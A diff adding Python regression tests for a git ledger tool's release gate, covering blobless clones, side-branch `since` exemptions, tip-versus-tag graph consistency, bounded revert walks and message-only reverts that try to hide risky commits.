+        self.assertEqual(len([d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]), 1)
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+
+class Harn027Round7Test(BreakerCase):
+    """HARN-027 breaker round 7 (past the cap): reading the committed `[ledger] since` failed in a blobless clone, so
+    the summary, `check` and the gate exited 2 (ESC-446); risky.toml's first `since` naming a side-branch commit
+    exempted that branch's risky work once merged (ESC-447); the tag gate read a narrower graph than `--tip`, so the
+    same commit passed and then was refused once tagged (ESC-448)."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S2_breaker7_a_blobless_clone_still_reads(self):
+        repo = self.project({"AUTH-001": story("AUTH-001")})
+        harness(repo, "chore: state\n\nNo-story: harness",
+                {".keelokit/state.toml": f'[ledger]\nsince = "{self.since}"\n'})
+        repo.publish()
+        repo.run(["git", "config", "uploadpack.allowFilter", "true"], repo.bare)
+        dest = self.tmp / "partial"
+        repo.run(["git", "clone", "-q", "--filter=blob:none", f"file://{repo.bare}", str(dest)], self.tmp)
+        clone = GitRepo(self.tmp, existing=dest)
+        harness(repo, "chore: gates\n\nNo-story: harness",
+                {".keelokit/state.toml": f'[gates]\nintake = "x"\n[ledger]\nsince = "{self.since}"\n'})
+        repo.publish()
+        clone.git("fetch", "-q", "origin")
+        clone.git("config", "remote.origin.url", test_ledger.OFFLINE)
+        for args in ([], ["--json"], ["show", "AUTH-001"], ["check"], ["--release", "v1.0.0", "--tip"]):
+            r = clone.ledger(*args)
+            with self.subTest(args=args):
+                self.assertNotIn("Traceback", r.stderr)
+                self.assertIn(r.returncode, (0, 1), r.stdout + r.stderr)
+
+    def test_HARN_027_S7_breaker10_a_first_risky_toml_since_exempts_the_branch_it_names(self):
+        """Round 7 read this as a hole (ESC-447) and round 10 as the documented adoption (ESC-452): the first
+        risky.toml's `since` names "work already done on a branch that lands later". It is fixed as the file first
+        reached the trunk and must name a commit that exists then, so it exempts only work made before the rule. The
+        gate and RISKY_OPEN honour it as `check` does."""
+        for close in (False, True):
+            with self.subTest(close=close):
+                repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))}, risky=None)
+                repo.git("checkout", "-q", "-b", "feature")
+                repo.commit("feat: risky\n\nPart-of: AUTH-001", {"scripts/verify.sh": "work\n"})
+                if close:
+                    repo.commit("feat: AUTH-001\n\nDone before adoption.\n\nStory: AUTH-001")
+                tip = repo.sha()
+                repo.git("push", "-q", "origin", "feature")
+                repo.git("checkout", "-q", "main")
+                harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML + f'since = "{tip}"\n'})
+                repo.git("merge", "-q", "--no-ff", "-m", "Merge feature", "feature", when=repo.next_date())
+                repo.publish()
+                code, diffs = self.check(repo)
+                self.assertEqual([d for d in diffs if d["code"] == "RISKY_OPEN" or d["level"] == "error"], [])
+                r = self.gate(repo, "v1.0.0", "--tip")
+                self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+
+    def test_HARN_027_S7_breaker7_tip_and_tag_read_the_same_graph(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.commit("feat: step 1\n\nPart-of: AUTH-001", {"scripts/verify.sh": "one\n"})
+        repo.git("checkout", "-q", "-b", "feature")
+        f = repo.commit("feat: step 2 (wip)\n\nPart-of: AUTH-001", {"apps/web/x.ts": "x\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, f)
+        repo.commit("docs: AUTH-001 round 1\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo.publish()
+        tip = self.gate(repo, "v1.0.0", "--tip").returncode
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "--tags")
+        self.assertEqual(self.gate(repo, "v1.0.0").returncode, tip)
+        self.assertEqual(tip, 0)
+
+
+class Harn027Round8Test(BreakerCase):
+    """HARN-027 breaker round 8 (past the cap): the summary read the first risky.toml's blob for RISKY_OPEN, so a
+    blobless clone whose risky.toml was edited since exited 2 (ESC-449); and the summary walked the whole history once
+    per revert and scanned every commit's paths, several times its old cost on a large history (ESC-450)."""
+
+    @staticmethod
+    def module():
+        import importlib.util
+        import sys
+        spec = importlib.util.spec_from_file_location("keelokit_ledger_harn027", LEDGER)
+        module = importlib.util.module_from_spec(spec)
+        sys.modules[spec.name] = module
+        spec.loader.exec_module(module)
+        return module
+
+    def test_HARN_027_S2_breaker8_a_blobless_clone_with_an_edited_risky_toml_still_reads(self):
+        repo = self.project({"AUTH-001": story("AUTH-001")})
+        harness(repo, "chore: more rules\n\nNo-story: harness", {RISKY: RISKY_TOML.replace("rounds = 3", "rounds = 2")})
+        repo.publish()
+        repo.run(["git", "config", "uploadpack.allowFilter", "true"], repo.bare)
+        dest = self.tmp / "partial8"
+        repo.run(["git", "clone", "-q", "--filter=blob:none", f"file://{repo.bare}", str(dest)], self.tmp)
+        clone = GitRepo(self.tmp, existing=dest)
+        clone.git("config", "remote.origin.url", test_ledger.OFFLINE)
+        for args in ([], ["--json"], ["show", "AUTH-001"]):
+            r = clone.ledger(*args)
+            with self.subTest(args=args):
+                self.assertNotIn("Traceback", r.stderr)
+                self.assertIn(r.returncode, (0, 1), r.stdout + r.stderr)
+        # null when this git cannot read the first risky.toml's blob here (it cannot say), [] when it can (the
+        # fixture has no risky work): which one depends on git's version, never a failed summary
+        self.assertIn(json.loads(clone.ledger("--json").stdout)["risky_open"], (None, []))
+
+    def test_HARN_027_S2_breaker8_reverts_are_checked_with_a_bounded_walk(self):
+        module = self.module()
+
+        class Counting(dict):
+            lookups = 0
+
+            def get(self, key, default=None):
+                Counting.lookups += 1
+                return super().get(key, default)
+
+        n, reverts = 20000, 400
+        shas = [f"{i:040x}" for i in range(n)]
+        graph = Counting({s: ((shas[i - 1],) if i else ()) for i, s in enumerate(shas)})
+        log = [{"sha": s, "reverts": [shas[i - 3]] if i > 3 and i % (n // reverts) == 0 else []}
+               for i, s in enumerate(shas)][::-1]
+        out = module.ancestral_reverts(log, graph)
+        self.assertEqual(sum(len(c["reverts"]) for c in out), sum(len(c["reverts"]) for c in log),
+                         "every target is an ancestor here")
+        self.assertLess(Counting.lookups, 4 * n, "a walk bounded by each target, not the whole history per revert")
+
+    def test_HARN_027_S2_breaker8_the_summary_scans_no_whole_history_for_risky_paths(self):
+        repo, _ = Harn027RiskyOpenTest.open_work(self)
+        bindir = self.tmp / "shim8"
+        bindir.mkdir()
+        log = self.tmp / "argv8.log"
+        log.touch()
+        real = test_ledger.shutil.which("git", path=test_ledger.clean_env(self.tmp)["PATH"])
+        (bindir / "git").write_text(f'#!/bin/sh\nprintf \'%s\\n\' "$*" >> "{log}"\nexec "{real}" "$@"\n')
+        (bindir / "git").chmod(0o755)
+        r = repo.ledger(path=f"{bindir}{os.pathsep}{test_ledger.clean_env(self.tmp)['PATH']}")
+        self.assertIn("AUTH-001 (2, since", r.stdout, r.stdout + r.stderr)
+        scans = [line for line in log.read_text().splitlines() if " log " in f" {line} " and ":(glob)" in line]
+        self.assertEqual(scans, [], "risky paths are asked of the open stories' commits only (diff-tree --stdin)")
+
+
+class Harn027Round9Test(BreakerCase):
+    """HARN-027 breaker round 9 (past the cap): a `[ledger] since` naming a side-branch commit, set before the rule,
+    exempted that branch's risky work merged after the rule's start (ESC-451). With a rule start, RISKY_OPEN and the
+    gate exempt what the start exempts and nothing more: a since past it needs a state.toml change after the start,
+    which exempts nothing (ESC-441)."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S1_breaker9_a_since_on_a_side_branch_exempts_nothing_after_the_rule(self):
+        repo = GitRepo(self.tmp, name="work-r9")
+        repo.commit("docs: plan\n\nNo-story: docs",
+                    {path_of("AUTH-001"): story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.git("checkout", "-q", "-b", "feature")
+        w = repo.commit("feat: risky\n\nPart-of: AUTH-001", {"scripts/verify.sh": "evil\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        state = f'[ledger]\nsince = "{w}"\nenforce = "block"\n'
+        harness(repo, "chore: adopt\n\nNo-story: harness", {".keelokit/state.toml": state})
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        repo.git("merge", "-q", "--no-ff", "-m", "Merge feature", "feature", when=repo.next_date())
+        repo.publish()
+        found = [d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual(len(found), 1)
+        self.assertIn(w[:12], found[0]["detail"])
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+
+class Harn027Round11Test(BreakerCase):
+    """HARN-027 breaker round 11 (past the cap): in a partial clone, a revert message naming no commit made the batch
+    check fail and every revert message count on its word, so a message-only "revert" of an open story's risky commit
+    hid it from RISKY_OPEN and the gate (ESC-453). RISKY_OPEN and the gate count no revert they could not check."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S1_breaker11_a_partial_clone_counts_no_revert_on_its_word(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/x.md",))})
+        w = repo.commit("feat: auth\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo pwned\n"})
+        repo.commit(f"docs: tidy\n\nThis reverts commit {w}.\n\nNo-story: docs", {"docs/a.md": "a\n"})
+        repo.commit(f"docs: more\n\nThis reverts commit {'d' * 40}.\n\nNo-story: docs", {"docs/b.md": "b\n"})
+        repo.publish()
+        repo.run(["git", "config", "uploadpack.allowFilter", "true"], repo.bare)
+        dest = self.tmp / "partial11"
+        repo.run(["git", "clone", "-q", "--filter=blob:none", f"file://{repo.bare}", str(dest)], self.tmp)
+        clone = GitRepo(self.tmp, existing=dest)
+        clone.git("config", "remote.origin.url", test_ledger.OFFLINE)
+        for where in (repo, clone):
+            with self.subTest(clone=where is clone):
+                r = where.ledger("check", "--json")
+                self.assertIn("RISKY_OPEN", [d["code"] for d in json.loads(r.stdout)["diffs"]], r.stdout + r.stderr)
+                r = self.gate(where, "v1.0.0", "--tip")
+                self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+                self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
